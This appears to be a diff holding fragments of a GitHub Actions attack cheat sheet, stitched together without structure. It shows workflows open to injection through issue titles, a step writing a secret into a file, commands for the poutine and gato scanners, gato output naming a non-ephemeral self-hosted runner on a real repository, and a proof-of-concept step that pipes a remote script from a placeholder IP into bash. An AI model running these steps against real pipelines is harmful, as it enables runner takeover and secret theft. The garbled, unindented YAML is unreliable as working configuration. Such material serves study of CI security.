@@ -1,0 +1,41 @@
+on:
+push:
+pull_request:
+print_issue_title:
+runs-on: ubuntu-latest
+name: Command execution
+- run: echo whoami"
+name: example
+workflow_dispatch:
+branches: [ main ]
+runs-on: windows-2019
+- name: Execute
+run: |
+$ docker run ghcr.io/boostsecurityio/poutine:latest
+$ poutine analyze_local .
+$ poutine -token "$GH_TOKEN" analyze_repo messypoutine/gravy-overflow
+$ poutine -token "$GH_TOKEN" analyze_org messypoutine
+$ poutine -token "$GL_TOKEN" -scm gitlab -scm-base-uri https://example.com org/repo
+- uses: non-existing-org/checkout-action
+name: Print issue title
+- run: echo "${{github.event.issue.title}}"
+environment: env
+- name: Access Secrets
+env:
+SUPER_SECRET_TOKEN: ${{ secrets.SUPER_SECRET_TOKEN }}
+echo SUPER_SECRET_TOKEN=$SUPER_SECRET_TOKEN >> local.properties
+gato -s enumerate -t targetOrg -oJ target_org_gato.json
+gato e --repository vercel/next.js
+[+] The authenticated user is: swisskyrepo
+[+] The GitHub Classic PAT has the following scopes: repo, workflow
+- Enumerating: vercel/next.js!
+[+] The repository contains a workflow: build_and_deploy.yml that might execute on self-hosted runners!
+[+] The repository vercel/next.js contains a previous workflow run that executed on a self-hosted runner!
+- The runner name was: nextjs-hel1-22 and the machine name was nextjs-hel1-22 and the runner type was repository in the Default group with the following labels: self-hosted, linux, x64, metal
+[!] The repository contains a non-ephemeral self-hosted runner!
+[-] The user can only pull from the repository, but forking is allowed! Only a fork pull-request based attack would be possible.
+name: POC
+security:
+runs-on: non-ephemeral-runner-name
+- name: cmd-exec
+curl -k https://ip.ip.ip.ip/exec.sh | bash
